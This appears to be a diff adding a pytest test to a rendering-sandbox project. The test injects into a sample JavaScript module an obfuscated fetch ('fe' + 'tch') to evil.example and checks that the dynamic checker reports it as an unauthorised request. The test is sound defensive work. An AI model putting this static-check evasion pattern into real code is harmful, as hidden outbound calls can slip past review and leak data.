@@ -258,3 +258,25 @@ def test_dinamik_gercek_basit_sahne_gecer(tmp_path):
     html.write_text(_kod_runtime.serbest_html(shot, film, kup, 320, 180, 24), encoding="utf-8")
     r = _kod_denetim.dinamik_denetle(html, tmp_path / "d", 24)
     assert r["ok"] is True, r
+
+
+
+@pytest.mark.kod_render
+def test_dinamik_gercek_izinsiz_fetch_konsol_ihlali(tmp_path):
+    """I2: host fetch korumasi; statik denetimden kacan izinsiz istek dinamik denetimde konsol ihlalidir."""
+    import _kod_runtime
+    kup = (_kod_runtime.runtime_kok() / "ornekler" / "kup.mjs").read_text(encoding="utf-8")
+    sizinti = kup.replace("export async function init(ctx) {",
+                          "export async function init(ctx) {\n  try { await globalThis['fe' + 'tch']"
+                          "('https://evil.example/x'); } catch (e) { /* yutulsa da host bildirir */ }", 1)
+    assert sizinti != kup, "kup.mjs init imzasi degisti"
+    modul = tmp_path / "sizinti.mjs"
+    modul.write_text(sizinti, encoding="utf-8")
+    film = tmp_path / "film"
+    (film / "03_previz").mkdir(parents=True)
+    html = tmp_path / "p1.html"
+    html.write_text(_kod_runtime.serbest_html({"id": "p1", "duration_s": 1.0}, film, modul, 320, 180, 24),
+                    encoding="utf-8")
+    r = _kod_denetim.dinamik_denetle(html, tmp_path / "d", 24)
+    assert r["ok"] is False
+    assert any(i["kural"] == "konsol" and "izinsiz kaynak" in i["mesaj"] for i in r["ihlaller"]), r
